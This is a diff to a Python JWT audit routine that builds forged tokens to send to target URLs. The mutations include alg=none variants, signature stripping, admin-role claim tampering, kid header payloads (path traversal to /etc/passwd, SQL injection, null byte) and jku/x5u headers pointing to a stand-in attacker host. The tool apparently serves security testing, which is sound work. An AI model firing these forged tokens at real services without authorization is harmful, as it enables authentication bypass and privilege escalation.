@@ -167,15 +167,24 @@ def run(targets: List[str], auth_token: str = None, jwt_audit: str = None):
         print("[ERROR] jwt_audit: token is not a decodable JWT", flush=True)
         return []
 
-    mutations = {
-        "alg=none": _forge({**header, "alg": "none"}, payload, ""),
-        "stripped signature": _forge(header, payload, ""),
-        "expired": _forge(header, {**payload, "exp": int(time.time()) - 3600}, sig),
-        "role tamper": _forge(header, {**payload, "role": "admin", "is_admin": True}, sig),
-        "kid traversal": _forge({**header, "kid": "../../../../etc/passwd"}, payload, sig),
-        "jku injection": _forge({**header, "jku": "https://attacker.invalid/jwks.json"},
-                                payload, sig),
-    }
+    mutations = {}
+    for none_alg in ("none", "None", "NONE", "nOnE"):
+        mutations[f"alg={none_alg}"] = _forge({**header, "alg": none_alg}, payload, "")
+    mutations["stripped signature"] = _forge(header, payload, "")
+    mutations["expired"] = _forge(header, {**payload, "exp": int(time.time()) - 3600}, sig)
+    mutations["exp removed"] = _forge(header, {k: v for k, v in payload.items()
+                                               if k != "exp"}, sig)
+    for claim, value in (("is_admin", True), ("admin", True), ("role", "admin"),
+                         ("role", "superadmin"), ("user_id", 1),
+                         ("tenant_id", "admin"), ("sub", "admin")):
+        mutations[f"claim {claim}"] = _forge(header, {**payload, claim: value}, sig)
+    for kid in ("../../../../etc/passwd", "..%2f..%2fetc%2fpasswd",
+                "' OR 1=1--", "null", "\x00"):
+        mutations[f"kid {kid}"] = _forge({**header, "kid": kid}, payload, sig)
+    mutations["jku injection"] = _forge(
+        {**header, "jku": "https://attacker.invalid/jwks.json"}, payload, sig)
+    mutations["x5u injection"] = _forge(
+        {**header, "x5u": "https://attacker.invalid/cert.pem"}, payload, sig)
 
     for base in targets:
         ok, why = probe_reachable(requests.Session(), base)
